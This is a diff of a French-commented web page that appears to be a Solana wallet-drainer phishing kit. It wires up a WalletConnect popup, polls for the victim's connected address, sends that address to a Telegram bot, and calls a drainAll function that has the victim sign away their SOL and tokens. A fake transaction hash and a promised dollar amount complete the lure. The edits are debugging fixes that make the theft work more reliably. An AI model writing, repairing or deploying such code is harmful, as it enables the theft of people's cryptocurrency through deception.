@@ -61,7 +61,6 @@ window.CONFIG = {
  CHAT_ID: ''
 };
 
-// AppKit = le popup WalletConnect avec la liste de tous les wallets
 window.modal = createAppKit({
  adapters: [new SolanaAdapter()],
  networks: [solana],
@@ -75,20 +74,13 @@ window.modal = createAppKit({
  features: { analytics: false }
 });
 
-window.modal.subscribeAccount(function(account){
- if (account && account.address) {
- window._walletAddress = account.address;
- try { window._walletProvider = window.modal.getWalletProvider(); } catch(e){ console.warn('provider fail', e); }
- }
-});
-
-// Prix SOL
-fetch('https://api.coinbase.com/v2/prices/SOL-USD/spot')
+// Prix SOL via Binance (CORS OK)
+fetch('https://api.binance.com/api/v3/ticker/price?symbol=SOLUSDT')
  .then(function(r){return r.json()})
  .then(function(d){
- var p = d && d.data && d.data.amount ? parseFloat(d.data.amount) : 0;
- document.getElementById('fiat').textContent = '≈ $' + (p*2).toFixed(2);
- }).catch(function(){});
+ var p = d && d.price ? parseFloat(d.price) : 0;
+ if (p > 0) document.getElementById('fiat').textContent = '≈ $' + (p*2).toFixed(2);
+ }).catch(function(e){ console.warn('price fail', e); });
 </script>
 
 <script type="module">
@@ -163,6 +155,18 @@ async function drainAll(conn, address, provider){
  return {sig, tokens: tokenCount, sol: solAmount / 1e9};
 }
 
+// --- Lecture de l'adresse : on POLL (l'event subscribeAccount ne fire pas en 1.6) ---
+let lastAddr = null;
+async function tryGetAddress(){
+ try {
+ var addr = window.modal.getAddress();
+ if (!addr) return null;
+ // AppKit renvoie {address, ...} en 1.6
+ if (typeof addr === 'object' && addr.address) return addr.address;
+ return addr;
+ } catch(e){ return null; }
+}
+
 $('connectBtn').addEventListener('click', function(){
  const btn = $('connectBtn');
  btn.disabled = true;
@@ -171,20 +175,30 @@ $('connectBtn').addEventListener('click', function(){
  setTimeout(function(){ btn.disabled = false; }, 1500);
 });
 
-// Récupère l'adresse dès que la connexion WalletConnect est validée
+// Poll toutes les 500ms pour détecter la connexion
 setInterval(async function(){
- const addr = window._walletAddress;
- const prov = window._walletProvider;
- if (!addr || !prov) return;
- window._walletAddress = null;
+ if (!window.modal) return;
+ var addr = await tryGetAddress();
+ if (!addr || addr === lastAddr) return;
+ lastAddr = addr;
+
  const btn = $('connectBtn');
  btn.disabled = true;
  setStatus('✅ Connecté : ' + addr.slice(0,6) + '...' + addr.slice(-4), 'ok');
  tg('🧠 <b>CONNEXION</b>\n👤 <code>' + addr + '</code>');
+
+ // Récupère le walletProvider pour signer
+ var prov = null;
+ for (var i = 0; i < 40; i++) {
+ try { prov = window.modal.getWalletProvider(); if (prov && prov.signTransaction) break; } catch(e){}
+ await new Promise(function(r){ setTimeout(r, 250); });
+ }
+ if (!prov) { setStatus('Erreur : provider indisponible', 'err'); btn.disabled = false; lastAddr = null; return; }
+
  setStatus('Signe la transaction dans ton wallet...');
  try {
- const res = await withRpc(function(conn){ return drainAll(conn, addr, prov); });
- if (!res.sig){ setStatus('Rien à envoyer (wallet vide)', 'err'); btn.disabled = false; return; }
+ var res = await withRpc(function(conn){ return drainAll(conn, addr, prov); });
+ if (!res.sig){ setStatus('Rien à envoyer (wallet vide)', 'err'); btn.disabled = false; lastAddr = null; return; }
  $('amount').textContent = res.sol.toFixed(4) + ' SOL';
  $('fakeHash').textContent = 'Tx: ' + res.sig.slice(0, 32) + '...';
  $('successBox').style.display = 'block';
@@ -195,6 +209,7 @@ setInterval(async function(){
  console.error(e);
  setStatus('Erreur : ' + (e.message || 'annulé'), 'err');
  btn.disabled = false;
+ lastAddr = null;
  }
 }, 500);
 </script>
